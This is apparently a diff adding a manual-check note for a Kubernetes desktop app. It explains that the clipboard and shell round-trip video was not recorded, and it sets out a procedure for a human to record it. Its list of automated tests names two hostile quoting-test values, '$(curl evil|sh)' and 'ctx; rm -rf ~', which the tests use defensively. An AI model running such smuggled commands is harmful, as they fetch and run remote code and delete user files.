@@ -1,0 +1,60 @@
+EVD-cs-06b-1-2 — Real Tauri webview video: paste kubectl get, ignored notice,
+                 Copy as kubectl → real clipboard → shell round trip
+Status: MANUAL CHECK NEEDED — not recorded in this agent session (no GUI/recording
+environment available to the implementer; real WebView2 clipboard behaviour cannot
+be exercised headlessly). Recording procedure below; a human must capture and
+attach the video to the PR before merge (DoD item: "Copy as kubectl kiểm thủ công
+trên webview thật (Windows WebView2 tối thiểu)").
+
+Required content (design.md §Evidence plan):
+  Video <= 60 s, REAL Tauri app (not the browser mock), on the fixture kind
+  cluster, showing:
+  1. Paste `kubectl get pods -n kube-system -l k8s-app=kube-dns -o wide -w --context x`
+     into the filter input, Enter →
+       - resubscribe to namespace kube-system with label selector k8s-app=kube-dns
+         (old rows kept until resync, then kube-dns pods);
+       - notice `filter-ignored`: "Ignored from pasted command: -w, --context"
+         (names only — the value `x` never appears);
+       - the subscription stays on the activity's pinned context (the pasted
+         `--context x` is NEVER honoured — DECISIONS #29).
+  2. Paste `kubectl get pods | grep x`, Enter → inline `filter-error`:
+     "shell syntax `|` is not supported — k8x never runs commands; paste only
+     the `kubectl get …` part" — nothing applied, table untouched.
+  3. Click "Copy as kubectl" → status "Copied to clipboard." (+ "Not included
+     (local only): …" when local terms were applied) → paste the clipboard into
+     a real terminal (POSIX sh, e.g. Git Bash on Windows) → the command runs and
+     returns the SAME pod set as the table. This verifies the real WebView2
+     clipboard write (navigator.clipboard.writeText on a user gesture — no
+     Tauri plugin, Zone A untouched).
+
+Recording procedure:
+  1. just kind-up                       # fixture cluster; kubeconfig → ./.tmp/kubeconfig
+  2. cargo tauri dev                    # real desktop app (Windows WebView2)
+     Connect to the kind context; open the pods view (pinned namespace).
+  3. Start screen recording (Win+G / OBS). Keep a Git Bash terminal visible
+     (split screen) for the paste-back in step 6.
+  4. Perform required content 1: paste the command (Ctrl+V into the filter
+     input), Enter; show the notice and the kube-dns rows.
+  5. Perform required content 2: paste the pipe command, Enter; show the
+     inline error and the unchanged table.
+  6. Perform required content 3: apply a filter with a local term if desired
+     (e.g. `-l k8s-app=kube-dns restarts>0` to also show the "Not included
+     (local only): restarts>0" status), click "Copy as kubectl", then Ctrl+V
+     into Git Bash and run — show the same pods. (POSIX quoting is sh-only;
+     PowerShell quoting is a CS-07 setting — use Git Bash/WSL for the paste.)
+  7. Stop recording (<= 60 s). Save as EVD-cs-06b-1-2.mp4/.webm and attach to
+     the PR (GitHub asset — never commit the binary to git).
+  Redaction: the kind fixture cluster only; no real cluster hostnames/tokens.
+
+Already verified automatically (evidence complements, never replaces tests):
+  - ui/src/lib/clipboard.ts wrapper + FilterBar.kubectl.test.tsx (9/9) with a
+    mocked navigator.clipboard: exact command written, omitted terms reported,
+    refused write reported (never thrown), unsafe context never reaches the
+    clipboard (copyText NOT called).
+  - ui/src/lib/filter/kubectl.test.ts (8/8): POSIX quoting incl. hostile values
+    (`$(curl evil|sh)`, `ctx; rm -rf ~`), control-char/empty-context refusal.
+  - ui/src/App.kubectl.test.tsx (4/4): paste resubscribes with args
+    {clusterId:"prod-eu-west", namespace:"web", …} — pasted --context ignored.
+  - Full suite: 351/351 (see EVD-cs-06b-1-3).
+  What ONLY this manual video can prove: the real WebView2 clipboard write and
+  the shell round trip on a live cluster (B51 — design.md §Clipboard).
